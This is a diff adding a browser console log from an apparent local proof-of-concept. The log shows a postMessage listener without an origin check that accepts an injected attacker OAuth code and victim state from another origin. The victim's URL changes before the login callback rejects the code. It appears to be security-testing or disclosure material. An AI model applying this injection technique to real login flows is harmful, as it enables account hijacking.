@@ -1,0 +1,20 @@
+[log] Victim loaded at http://127.0.0.1:8001 (top-level page)
+[log] postMessage listener installed (no origin check, as in connectWallet.ts L134-L149)
+[error] Failed to load resource: the server responded with a status of 404 (Not Found)
+[log] >>> simulated "user clicked Login": stored state 85f21136eef948338f67cf777522db90 (verifier 19f74d9c68...)
+[log] >>> instructed embedded widget to fire postMessage with state=85f21136eef948338f67...
+[log] >>> [VULN] message received from origin=http://localhost:8002
+[log]     payload: code=ATTACKER_AUTH_CODE_x..., state=85f21136eef948338f67...
+[log]     URL mutated: http://127.0.0.1:8001/?code=ATTACKER_AUTH_CODE_xyz789&state=85f21136eef948338f67cf777522db90
+[error] Failed to load resource: the server responded with a status of 403 ()
+[log]     auth.loginCallback() rejected: Invalid authorization code
+
+----- VICTIM ON-PAGE LOG -----
+[2026-05-10T12:26:45.156Z] Victim loaded at http://127.0.0.1:8001 (top-level page)
+[2026-05-10T12:26:45.157Z] postMessage listener installed (no origin check, as in connectWallet.ts L134-L149)
+[2026-05-10T12:26:47.848Z] >>> simulated "user clicked Login": stored state 85f21136eef948338f67cf777522db90 (verifier 19f74d9c68...)
+[2026-05-10T12:26:49.405Z] >>> instructed embedded widget to fire postMessage with state=85f21136eef948338f67...
+[2026-05-10T12:26:49.407Z] >>> [VULN] message received from origin=http://localhost:8002
+[2026-05-10T12:26:49.407Z]     payload: code=ATTACKER_AUTH_CODE_x..., state=85f21136eef948338f67...
+[2026-05-10T12:26:49.408Z]     URL mutated: http://127.0.0.1:8001/?code=ATTACKER_AUTH_CODE_xyz789&state=85f21136eef948338f67cf777522db90
+[2026-05-10T12:26:50.076Z]     auth.loginCallback() rejected: Invalid authorization code
